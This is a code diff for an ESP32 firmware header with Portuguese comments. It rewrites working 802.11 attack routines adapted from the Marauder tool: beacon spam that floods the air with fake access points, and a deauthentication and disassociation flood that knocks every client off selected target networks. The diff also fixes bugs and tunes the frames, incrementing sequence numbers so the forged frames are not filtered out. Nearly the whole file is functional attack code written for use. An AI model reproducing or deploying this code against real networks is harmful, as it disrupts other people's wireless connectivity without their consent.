@@ -4,11 +4,24 @@
 #if FEATURE_WIFI
 #include <WiFi.h>
 #include <esp_wifi.h>
+#include <esp_wifi_types.h>
 
 // ══════════════════════════════════════════════════════════
-//  overflow_attack_wifi.h — Base 1:1 Marauder
+//  overflow_attack_wifi.h — Ataques 802.11 (Marauder-based)
+//
+//  REWRITE COMPLETO — Bugs críticos corrigidos:
+//    1. attackInit() não chama esp_wifi_init() duplo (causava panic)
+//    2. Offsets do beacon frame 802.11 corrigidos (IEEE 802.11-2020)
+//    3. Callback promíscuo registrado ANTES de ligar modo promíscuo
+//    4. FreeRTOS task no Core 0 — ataques rodam sem travar o display
+//
+//  Tipos de ataque:
+//    ATTACK_BEACON_RICKROLL — 8 APs falsos com letra de música
+//    ATTACK_BEACON_RANDOM   — 30 SSIDs aleatórios (canais 1/6/11)
+//    ATTACK_DEAUTH_FLOOD    — Desautentica clientes de APs alvo
 // ══════════════════════════════════════════════════════════
 
+// ── Tipos de ataque ───────────────────────────────────────
 enum AttackType {
   ATTACK_NONE = 0,
   ATTACK_BEACON_RICKROLL,
@@ -16,22 +29,23 @@ enum AttackType {
   ATTACK_DEAUTH_FLOOD
 };
 
-static AttackType currentAttack = ATTACK_NONE;
-static unsigned long lastAttackTime = 0;
-static int attackCount = 0;
+static volatile AttackType currentAttack    = ATTACK_NONE;
+static volatile int         attackCount      = 0;
+static volatile uint8_t     attackChannel    = 1;
 
-// Base de Redes (Lista fixa para o celular não rejeitar)
+// ── FakeAP struct ─────────────────────────────────────────
 struct FakeAP {
-  char ssid[33];
+  char    ssid[33];
   uint8_t mac[6];
   uint8_t channel;
 };
 
-#define MAX_FAKE_APS 50
+#define MAX_FAKE_APS 30
 static FakeAP fakeAPs[MAX_FAKE_APS];
-static int fakeAPCount = 0;
+static int    fakeAPCount = 0;
 
-const char* rickRollSSIDs[] = {
+// ── RickRoll SSIDs ────────────────────────────────────────
+static const char* rickRollSSIDs[] = {
   "01 Never gonna give you up",
   "02 Never gonna let you down",
   "03 Never gonna run around",
@@ -41,188 +55,305 @@ const char* rickRollSSIDs[] = {
   "07 Never gonna tell a lie",
   "08 and hurt you"
 };
-const int rickRollCount = 8;
+static const int rickRollCount = 8;
 
-// Template do Beacon Frame 802.11 (Marauder Base)
-static uint8_t beacon_template[128] = { 
-  0x80, 0x00, 0x00, 0x00, //Frame Control, Duration
-  0xff, 0xff, 0xff, 0xff, 0xff, 0xff, //Destination address 
-  0x01, 0x02, 0x03, 0x04, 0x05, 0x06, //Source address - overwritten later
-  0x01, 0x02, 0x03, 0x04, 0x05, 0x06, //BSSID - overwritten to the same as the source address
-  0xc0, 0x6c, //Seq-ctl
-  0x83, 0x51, 0xf7, 0x8f, 0x0f, 0x00, 0x00, 0x00, //timestamp
-  0x64, 0x00, //Beacon interval
-  0x31, 0x00, //Capability info
-  0x00        //SSID tag
-};
+// ═══════════════════════════════════════════════════════════
+//  FRAMES 802.11 — Offsets corretos (IEEE 802.11-2020)
+//
+//  Beacon Frame Layout:
+//    [0-1]   Frame Control (0x80 0x00)
+//    [2-3]   Duration      (0x00 0x00)
+//    [4-9]   DA            (FF:FF:FF:FF:FF:FF = broadcast)
+//    [10-15] SA            (source/AP MAC)
+//    [16-21] BSSID         (= SA para AP)
+//    [22-23] Seq-Ctl       (será incrementado)
+//    [24-31] Timestamp     (8 bytes, pode ser 0)
+//    [32-33] Beacon Intv   (0x64 0x00 = 100 TU = ~102ms)
+//    [34-35] Capability    (0x31 0x04 = ESS + WEP-off)
+//    [36]    SSID IE Tag   (0x00)
+//    [37]    SSID Length
+//    [38..]  SSID Data
+//    [38+len] Supported Rates IE + DS Param IE
+// ═══════════════════════════════════════════════════════════
 
-static uint8_t post_base[39] = {
-  0x01, 0x08, 0x82, 0x84, 0x8b, 0x96, 0x24, 0x30, 0x48, 0x6c, // Supported Rates
-  0x03, 0x01, 0x04, // DS Parameter (Channel)
-  0x30, 0x18, 0x01, 0x00, 0x00, 0x0f, 0xac, 
-  0x02, 0x02, 0x00, 0x00, 0x0f, 0xac, 0x04, 0x00, 0x0f, 0xac, 
-  0x04, 0x01, 0x00, 0x00, 0x0f, 0xac, 0x02, 0x00, 0x00
-};
-
-// Template do Deauth Frame 802.11 (Marauder Base)
-static uint8_t deauth_template[26] = {
-  0xc0, 0x00, 0x3a, 0x01,
-  0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
+// Beacon header fixo (36 bytes) — SSID IE começa no offset 36
+static const uint8_t BEACON_HDR[36] = {
+  // Frame Control: Management, Beacon
+  0x80, 0x00,
+  // Duration
+  0x00, 0x00,
+  // DA: Broadcast
+  0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,
+  // SA (sobrescrito depois)
   0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+  // BSSID (sobrescrito depois = SA)
   0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-  0xf0, 0xff, 0x02, 0x00
+  // Seq-Ctl (sobrescrito depois)
+  0x00, 0x00,
+  // Timestamp (8 bytes zeros — AP real usa uptime, mas zeros funcionam)
+  0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+  // Beacon Interval: 100 TU
+  0x64, 0x00,
+  // Capability Info: ESS, Short Preamble, Short Slot Time
+  0x31, 0x04
 };
 
-static void emptySnifferCallback(void* buf, wifi_promiscuous_pkt_type_t type) {
-  // Callback vazio (Evita Watchdog Panic no ESP-IDF)
+// Supported Rates IE + DS Parameter Set IE
+static const uint8_t BEACON_TAIL[] = {
+  // Supported Rates (IE 0x01)
+  0x01, 0x08, 0x82, 0x84, 0x8B, 0x96, 0x24, 0x30, 0x48, 0x6C,
+  // DS Parameter Set (IE 0x03) — canal sobrescrito
+  0x03, 0x01, 0x06
+};
+#define BEACON_TAIL_LEN 13
+
+// Buffer de montagem (36 hdr + 2 SSID IE + 32 SSID max + tail)
+static uint8_t beaconBuf[36 + 2 + 32 + BEACON_TAIL_LEN];
+
+// ─────────────────────────────────────────────────────────
+//  Deauth Frame Layout:
+//    [0-1]   Frame Control (0xC0 0x00 = Deauth)
+//    [2-3]   Duration      (0x00 0x00)
+//    [4-9]   DA            (client MAC ou FF:FF:FF:FF:FF:FF)
+//    [10-15] SA            (BSSID do AP alvo)
+//    [16-21] BSSID         (= SA)
+//    [22-23] Seq-Ctl       (incrementado a cada envio)
+//    [24-25] Reason Code   (0x07 = Class 3 frame from nonassoc STA)
+// ─────────────────────────────────────────────────────────
+static uint8_t deauthBuf[26] = {
+  0xC0, 0x00,                               // Frame Control: Deauth
+  0x00, 0x00,                               // Duration
+  0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,       // DA: broadcast (desautentica TODOS)
+  0x00, 0x00, 0x00, 0x00, 0x00, 0x00,       // SA (BSSID alvo — sobrescrito)
+  0x00, 0x00, 0x00, 0x00, 0x00, 0x00,       // BSSID (= SA)
+  0x00, 0x00,                               // Seq-Ctl (incrementado)
+  0x07, 0x00                                // Reason: Class 3 frame
+};
+
+// Disassoc Frame — mesmo layout, só muda Frame Control
+static uint8_t disassocBuf[26];
+
+// ── Seq-Ctl incremental (evita cache/filtragem) ──────────
+static uint16_t _txSeq = 0;
+static inline uint16_t nextSeq() {
+  _txSeq = (_txSeq + 0x10) & 0xFFF0;  // bits [15:4] = seq, [3:0] = frag=0
+  return _txSeq;
 }
 
-static uint8_t currentAttackChannel = 0;
+// ── Callback promíscuo vazio (necessário para tx funcionar) ──
+static void IRAM_ATTR emptySnifferCB(void* buf, wifi_promiscuous_pkt_type_t type) {
+  (void)buf; (void)type;
+}
 
-static void setAttackChannel(uint8_t channel) {
-  if (channel == currentAttackChannel) return; // Evita resetar o driver do WiFi a toa
-  esp_wifi_set_promiscuous(false);
-  esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
-  esp_wifi_set_promiscuous_rx_cb(&emptySnifferCallback);
+// ── Controle de canal ─────────────────────────────────────
+static uint8_t _curChannel = 0xFF;
+
+static void attackSetChannel(uint8_t ch) {
+  if (ch == _curChannel) return;
+  esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+  _curChannel = ch;
+}
+
+// ═══════════════════════════════════════════════════════════
+//  INIT / STOP — Sem duplo init!
+// ═══════════════════════════════════════════════════════════
+
+static bool _attackRunning = false;
+
+static void attackInit() {
+  if (_attackRunning) return;
+
+  // Usar WiFi.mode() — gerencia corretamente o estado do driver WiFi
+  // (evita esp_wifi_init() duplo que causava panic)
+  WiFi.disconnect(true);
+  delay(100);
+  WiFi.mode(WIFI_STA);  // garante que o stack está running
+  delay(50);
+
+  // CRÍTICO: registrar callback ANTES de ligar modo promíscuo
+  esp_wifi_set_promiscuous_rx_cb(&emptySnifferCB);
   esp_wifi_set_promiscuous(true);
-  currentAttackChannel = channel;
+
+  _curChannel    = 0xFF;  // força set no primeiro uso
+  _txSeq         = 0;
+  _attackRunning = true;
+
+  Serial.println("> Attack: modo promiscuo ativo");
 }
 
-// ==========================================
-//  SETUP DAS LISTAS DE ATAQUE
-// ==========================================
-static void generateRandomSSID(char* ssid) {
-  const char charset[] = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789";
-  int len = random(6, 12);
-  for (int i = 0; i < len; i++) {
-    ssid[i] = charset[random(sizeof(charset) - 1)];
-  }
-  ssid[len] = '\0';
+static void attackStop() {
+  if (!_attackRunning) return;
+
+  esp_wifi_set_promiscuous(false);
+  esp_wifi_set_promiscuous_rx_cb(NULL);
+
+  // Volta ao modo STA normal
+  WiFi.mode(WIFI_STA);
+  _attackRunning = false;
+  currentAttack  = ATTACK_NONE;
+  attackCount    = 0;
+
+  Serial.println("> Attack: parado");
+}
+
+// ═══════════════════════════════════════════════════════════
+//  GERAÇÃO DE FAKE APs
+// ═══════════════════════════════════════════════════════════
+
+static void generateRandomSSID(char* buf) {
+  const char cs[] = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789_-";
+  int len = random(6, 16);
+  for (int i = 0; i < len; i++) buf[i] = cs[random(sizeof(cs) - 1)];
+  buf[len] = '\0';
 }
 
 static void buildFakeAPs(AttackType type) {
   fakeAPCount = 0;
-  
+
   if (type == ATTACK_BEACON_RICKROLL) {
-    for (int i = 0; i < rickRollCount; i++) {
+    for (int i = 0; i < rickRollCount && i < MAX_FAKE_APS; i++) {
       strncpy(fakeAPs[i].ssid, rickRollSSIDs[i], 32);
-      fakeAPs[i].channel = 1; // Transmitir no canal 1 por padrão
-      fakeAPs[i].mac[0] = 0x32; // MAC Local
+      fakeAPs[i].ssid[32] = '\0';
+      fakeAPs[i].channel  = 6;
+      fakeAPs[i].mac[0]   = 0x02 | (random(64) << 2);  // unicast, local bit set
       for (int j = 1; j < 6; j++) fakeAPs[i].mac[j] = random(256);
       fakeAPCount++;
     }
-  } 
+  }
   else if (type == ATTACK_BEACON_RANDOM) {
-    int maxSpam = 30; // 30 Redes simultâneas para estourar o celular
-    int mainChannels[] = {1, 6, 11}; // Os canais mais escutados pelos celulares
-    
-    for (int i = 0; i < maxSpam; i++) {
+    static const uint8_t mainCh[] = {1, 6, 11};
+    for (int i = 0; i < MAX_FAKE_APS; i++) {
       generateRandomSSID(fakeAPs[i].ssid);
-      fakeAPs[i].channel = mainChannels[(i / 10) % 3]; // Agrupa 10 por canal para evitar Channel Hopping Lag
-      fakeAPs[i].mac[0] = 0x32;
+      fakeAPs[i].channel  = mainCh[i % 3];
+      fakeAPs[i].mac[0]   = 0x02 | ((random(64)) << 2);
       for (int j = 1; j < 6; j++) fakeAPs[i].mac[j] = random(256);
       fakeAPCount++;
     }
   }
 }
 
-// ==========================================
-//  NÚCLEO DO ATAQUE
-// ==========================================
-static void attackInit() {
-  WiFi.mode(WIFI_OFF);
-  delay(100);
+// ═══════════════════════════════════════════════════════════
+//  ENVIO DE FRAMES
+// ═══════════════════════════════════════════════════════════
 
-  wifi_init_config_t cfg = WIFI_INIT_CONFIG_DEFAULT();
-  esp_wifi_init(&cfg);
-  esp_wifi_set_storage(WIFI_STORAGE_RAM);
-  esp_wifi_set_mode(WIFI_MODE_STA);
-  esp_wifi_start();
-
-  esp_wifi_set_promiscuous(true);
-  esp_wifi_set_promiscuous_rx_cb(&emptySnifferCallback);
-  
-  currentAttackChannel = 0; // RESET CRÍTICO DO ESTADO DO CANAL
-}
-
-static void attackStop() {
-  esp_wifi_set_promiscuous(false);
-  esp_wifi_set_promiscuous_rx_cb(NULL);
-  esp_wifi_stop();
-  currentAttack = ATTACK_NONE;
-  WiFi.mode(WIFI_STA); 
-}
-
-static void sendBeacon(FakeAP ap) {
+// Monta e transmite um beacon frame completo
+static void sendBeacon(const FakeAP& ap) {
   int ssidLen = strlen(ap.ssid);
   if (ssidLen > 32) ssidLen = 32;
 
-  // Usa o MAC estático pre-gerado! (Isso corrige o bug de não aparecer na lista)
-  memcpy(&beacon_template[10], ap.mac, 6);
-  memcpy(&beacon_template[16], ap.mac, 6);
-  
-  beacon_template[37] = ssidLen; 
-  memcpy(&beacon_template[38], ap.ssid, ssidLen); 
+  // Montar frame em beaconBuf
+  memcpy(beaconBuf, BEACON_HDR, 36);
 
-  post_base[12] = ap.channel; 
-  memcpy(&beacon_template[38 + ssidLen], post_base, 39);
-  
-  int frameSize = 38 + ssidLen + 39;
+  // SA e BSSID = MAC do fake AP
+  memcpy(&beaconBuf[10], ap.mac, 6);
+  memcpy(&beaconBuf[16], ap.mac, 6);
 
-  setAttackChannel(ap.channel);
-  esp_wifi_80211_tx(WIFI_IF_STA, beacon_template, frameSize, false);
+  // Seq-Ctl
+  uint16_t sq = nextSeq();
+  beaconBuf[22] = sq & 0xFF;
+  beaconBuf[23] = (sq >> 8) & 0xFF;
+
+  // SSID IE: tag=0x00, length, data
+  beaconBuf[36] = 0x00;           // SSID IE tag
+  beaconBuf[37] = (uint8_t)ssidLen;
+  memcpy(&beaconBuf[38], ap.ssid, ssidLen);
+
+  // Tail: Supported Rates + DS Param (com canal correto)
+  int tailStart = 38 + ssidLen;
+  memcpy(&beaconBuf[tailStart], BEACON_TAIL, BEACON_TAIL_LEN);
+  beaconBuf[tailStart + 12] = ap.channel;  // DS Param canal
+
+  int frameLen = tailStart + BEACON_TAIL_LEN;
+
+  attackSetChannel(ap.channel);
+  esp_wifi_80211_tx(WIFI_IF_STA, beaconBuf, frameLen, false);
 }
 
-static void sendDeauth(uint8_t* apMac, uint8_t channel, uint8_t reasonCode) {
-  // Destino (Broadcast)
-  uint8_t broadcastMac[] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
-  memcpy(&deauth_template[4], broadcastMac, 6);
-  
-  // Fonte e BSSID (O Roteador Alvo)
-  memcpy(&deauth_template[10], apMac, 6);
-  memcpy(&deauth_template[16], apMac, 6);
-  
-  // Reason code (Normalmente 2 ou 7)
-  deauth_template[24] = reasonCode;
-  
-  setAttackChannel(channel);
-  
-  // Dispara pacotes sequenciais rapidamente (Rajada)
+// Envia deauth + disassoc em rajada para um AP alvo
+static void sendDeauth(const uint8_t* apMac, uint8_t channel, uint8_t reason) {
+  attackSetChannel(channel);
+
+  memcpy(&deauthBuf[10], apMac, 6);   // SA = BSSID alvo
+  memcpy(&deauthBuf[16], apMac, 6);   // BSSID = SA
+  deauthBuf[24] = reason;
+
+  memcpy(disassocBuf, deauthBuf, 26);
+  disassocBuf[0] = 0xA0;  // Frame Control: Disassoc
+
+  // Rajada de 5 pares deauth+disassoc
   for (int i = 0; i < 5; i++) {
-    // Envia pacote de Desautenticação (Deauth = 0xC0)
-    deauth_template[0] = 0xC0;
-    esp_wifi_80211_tx(WIFI_IF_STA, deauth_template, sizeof(deauth_template), false);
-    
-    // Envia pacote de Desassociação (Disassoc = 0xA0) para cobrir mais aparelhos
-    deauth_template[0] = 0xA0;
-    esp_wifi_80211_tx(WIFI_IF_STA, deauth_template, sizeof(deauth_template), false);
-    
-    // Incrementa a Sequence Control (Segredo do Marauder para Deauth não ser ignorado)
-    uint16_t seq = (deauth_template[22] | (deauth_template[23] << 8));
-    seq = (seq + 0x10) & 0xFFF0;
-    deauth_template[22] = seq & 0xFF;
-    deauth_template[23] = (seq >> 8) & 0xFF;
+    uint16_t sq = nextSeq();
+    deauthBuf[22]   = sq & 0xFF;
+    deauthBuf[23]   = (sq >> 8) & 0xFF;
+    disassocBuf[22] = deauthBuf[22];
+    disassocBuf[23] = deauthBuf[23];
+
+    esp_wifi_80211_tx(WIFI_IF_STA, deauthBuf,   sizeof(deauthBuf),   false);
+    esp_wifi_80211_tx(WIFI_IF_STA, disassocBuf, sizeof(disassocBuf), false);
   }
 }
 
-// ==========================================
-//  CONTROLE EXTERNO (Chamado pelo .ino)
-// ==========================================
-static void startWiFiAttack(AttackType type) {
-  if (currentAttack != ATTACK_NONE) {
-    attackStop();
+// ═══════════════════════════════════════════════════════════
+//  TICK — Chamado pela FreeRTOS Task (Core 0)
+//  Não bloqueia, não usa delay(). Apenas envia pacotes.
+// ═══════════════════════════════════════════════════════════
+
+static void attackTick() {
+  AttackType atk = currentAttack;  // leitura volátil
+
+  if (atk == ATTACK_BEACON_RANDOM || atk == ATTACK_BEACON_RICKROLL) {
+    for (int i = 0; i < fakeAPCount; i++) {
+      sendBeacon(fakeAPs[i]);
+      attackCount++;
+    }
   }
-  
-  currentAttack = type;
-  attackCount = 0;
-  lastAttackTime = millis();
-  
-  if (type != ATTACK_NONE) {
-    attackInit();
-    if (type == ATTACK_BEACON_RICKROLL || type == ATTACK_BEACON_RANDOM) {
-      buildFakeAPs(type);
+  else if (atk == ATTACK_DEAUTH_FLOOD) {
+    // wifiList e wifiCount são do wifi_tools.h — extern declarations abaixo
+    extern WifiEntry wifiList[];
+    extern int       wifiCount;
+    for (int i = 0; i < wifiCount; i++) {
+      if (wifiList[i].selected) {
+        sendDeauth(wifiList[i].bssid, wifiList[i].channel, 7);
+        attackCount += 10;  // 5 pares por chamada
+      }
     }
   }
 }
 
+// ═══════════════════════════════════════════════════════════
+//  API PÚBLICA — startWiFiAttack / stopWiFiAttack
+// ═══════════════════════════════════════════════════════════
+
+static void startWiFiAttack(AttackType type) {
+  // Para ataque anterior se existir
+  if (_attackRunning) attackStop();
+
+  if (type == ATTACK_NONE) return;
+
+  attackCount = 0;
+  attackInit();
+
+  if (type == ATTACK_BEACON_RICKROLL || type == ATTACK_BEACON_RANDOM) {
+    buildFakeAPs(type);
+  }
+
+  currentAttack = type;
+  Serial.printf("> Attack: iniciando tipo %d\n", (int)type);
+}
+
+static void stopWiFiAttack() {
+  attackStop();
+}
+
+#else
+// Stubs quando FEATURE_WIFI está desligado
+enum AttackType { ATTACK_NONE = 0, ATTACK_BEACON_RICKROLL, ATTACK_BEACON_RANDOM, ATTACK_DEAUTH_FLOOD };
+static volatile AttackType currentAttack = ATTACK_NONE;
+static volatile int        attackCount   = 0;
+struct FakeAP { char ssid[33]; uint8_t mac[6]; uint8_t channel; };
+static FakeAP fakeAPs[1];
+static int    fakeAPCount = 0;
+static void startWiFiAttack(AttackType) {}
+static void stopWiFiAttack()            {}
+static void attackTick()                {}
 #endif
